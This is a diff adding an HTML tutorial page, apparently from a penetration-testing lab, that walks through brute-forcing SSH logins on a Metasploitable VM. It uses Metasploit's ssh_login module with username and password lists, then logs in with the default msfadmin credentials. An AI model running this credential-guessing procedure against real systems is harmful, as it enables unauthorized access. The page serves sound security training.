@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secured Shell (SSH)</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+      body { font-family: 'Inter', sans-serif; }
+      pre { background-color: #f1f5f9; padding: 1rem; border-radius: 0.5rem; overflow-x: auto; }
+      code { font-family: monospace; }
+    </style>
+</head>
+<body class="bg-gray-100 text-gray-800 p-8">
+    <div class="max-w-4xl mx-auto bg-white rounded-lg shadow-xl p-8">
+        <a href="/" class="text-blue-600 hover:underline mb-6 block">&larr; Go Back</a>
+        <div class="markdown-content">
+            <h1>Secured Shell (SSH)</h1>
+            <p>Metasploiting <strong>SSH</strong> is a common task in penetration testing and is usually focused on brute-force attacks against the login credentials, as there are few public exploits for the SSH protocol itself. Metasploit provides a powerful auxiliary module for this purpose.</p>
+            <ol class="list-decimal list-inside pl-4 space-y-4">
+                <li>
+                    <p>Use <code>msfconsole</code> to open metaploit-framework console</p>
+                    <pre><code class="language-bash">root@attacker:~# msfconsole</code></pre>
+                    <pre><code class="language-bash">msf > </code></pre>
+                </li>
+                <li>
+                    <p>Search for the <code>ssh_login</code> for brute forcing.</p>
+                    <pre><code class="language-bash">msf > search ssh_login</code></pre>
+                    <p>normally <code>auxiliary/scanner/ssh/ssh_login</code> is the best module</p>
+                </li>
+                <li>
+                    <p>Use the index where the ssh_login module is, in this it is <code>0</code></p>
+                    <pre><code class="language-bash">msf > use 0</code></pre>
+                </li>
+                <li>
+                    <p>then you can check on how to use the exploit</p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > show options </code></pre>
+                </li>
+                <li>
+                    <p>I have prepared a <code>user.txt</code> for a list of common username, and <code>password.txt</code> for a list a common password also added <code>msfadmin</code> and both password and username,</p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > set USER_FILE user.txt</code></pre>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > set PASS_FILE password.txt</code></pre>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > set STOP_ON_SUCCESS true</code></pre>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > set RHOSTS {{ metasploitable_ip }}</code></pre>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > set VERBOSE true</code></pre>
+                </li>
+                <li>
+                    <p>And you can run now the exploit</p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > run</code></pre>
+                </li>
+                <li>
+                    <p>Now you ssh to the machine using the credentials you've get.</p>
+                    <pre><code class="language-bash">msf auxiliary(scanner/ssh/ssh_login) > exit -y</code></pre>
+                    <pre><code class="language-bash">root@attacker:~# ssh -oHostKeyAlgorithms=+ssh-dss msfadmin@{{ metasploitable_ip }}</code></pre>
+                    <p>then enter <code>msfadmin</code> as the password</p>
+                </li>
+            </ol>
+            <p class="mt-4 text-sm text-gray-500 italic">*Note: there is a need to add the option <code>-oHostKeyAlgorithms=+ssh-dss</code> since this ssh version uses old cryptograhic keys.</p>
+        </div>
+    </div>
+</body>
+</html>
+
